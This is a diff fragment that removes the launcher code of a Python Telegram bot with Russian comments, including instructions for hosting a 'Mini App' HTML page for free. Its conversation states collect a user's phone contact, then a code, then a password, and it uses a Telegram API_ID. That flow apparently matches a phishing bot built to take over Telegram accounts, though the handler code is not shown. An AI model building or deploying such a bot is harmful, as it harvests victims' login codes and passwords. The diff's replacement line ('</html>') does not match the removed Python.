-    print("🚀 ЗАПУСК TELEGRAM БОТА С REAL MINI APP")
-    print("=" * 60)
-    print(f"Время запуска: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}")
-    print(f"Токен бота: {BOT_TOKEN[:15]}...")
-    print(f"API ID: {API_ID}")
-    print("=" * 60)
-    
-    # Сохраняем HTML файл Mini App
-    save_mini_app_html()
-    
-    print("\n📱 **ИНСТРУКЦИЯ ПО MINI APP:**")
-    print("1. Файл 'mini_app.html' сохранен в текущей папке")
-    print("2. Загрузите его на бесплатный хостинг:")
-    print("   - GitHub Pages: Создайте репозиторий, загрузите файл,")
-    print("     включите GitHub Pages в настройках")
-    print("   - Replit: Создайте новый Repl, замените код на наш HTML")
-    print("   - Vercel: Загрузите файл, получите HTTPS ссылку")
-    print("3. Замените ссылку в коде бота (строка 561)")
-    print("=" * 60)
-    
-    try:
-        # Создаем приложение бота
-        application = Application.builder().token(BOT_TOKEN).build()
-        
-        # Создаем ConversationHandler
-        conv_handler = ConversationHandler(
-            entry_points=[CommandHandler('start', start_command)],
-            states={
-                GET_CONTACT: [
-                    MessageHandler(filters.StatusUpdate.WEB_APP_DATA, handle_webapp_data)
-                ],
-                WAIT_CODE: [
-                    MessageHandler(filters.CONTACT, handle_contact)
-                ],
-                GET_PASSWORD: [
-                    MessageHandler(filters.TEXT & ~filters.COMMAND, handle_password)
-                ]
-            },
-            fallbacks=[CommandHandler('cancel', cancel_command)]
-        )
-        
-        # Добавляем обработчик
-        application.add_handler(conv_handler)
-        
-        # Запускаем бота
-        print("\n✅ Бот запущен! Ищите его в Telegram...")
-        print("📱 Используйте команду /start для начала")
-        print("=" * 60)
-        
-        application.run_polling(allowed_updates=Update.ALL_TYPES)
-        
-    except InvalidToken:
-        print("❌ ОШИБКА: Неверный токен бота!")
-        print("Проверьте токен и попробуйте снова.")
-    except Exception as e:
-        print(f"❌ ОШИБКА ПРИ ЗАПУСКЕ: {e}")
-        import traceback
-        traceback.print_exc()
-
-# ========== ТОЧКА ВХОДА ==========
-if __name__ == '__main__':
-    main()
+</html>
